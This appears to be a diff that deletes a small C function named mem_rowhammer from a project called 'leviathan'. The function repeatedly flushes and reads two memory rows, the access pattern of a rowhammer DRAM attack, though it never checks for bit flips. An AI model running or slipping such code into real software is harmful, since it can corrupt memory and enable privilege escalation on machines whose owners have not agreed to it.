@@ -1,2 +1,0 @@
-#include "../../include/leviathan.h"
-void mem_rowhammer(void){u8*mem=(u8*)mmap(0,0x2000,PROT_READ|PROT_WRITE,MAP_PRIVATE|MAP_ANONYMOUS|MAP_HUGETLB,-1,0);if(mem==MAP_FAILED){mem=(u8*)mmap(0,0x2000,PROT_READ|PROT_WRITE,MAP_PRIVATE|MAP_ANONYMOUS,-1,0);}if(mem!=MAP_FAILED){volatile u8*row_a=mem;volatile u8*row_b=mem+0x1000;for(volatile u32 i=0;i<10000000;i++){_mm_clflush((void*)row_a);_mm_clflush((void*)row_b);volatile u8 va=*row_a;volatile u8 vb=*row_b;_mm_mfence();if(va!=0||vb!=0){}}munmap(mem,0x2000);}}
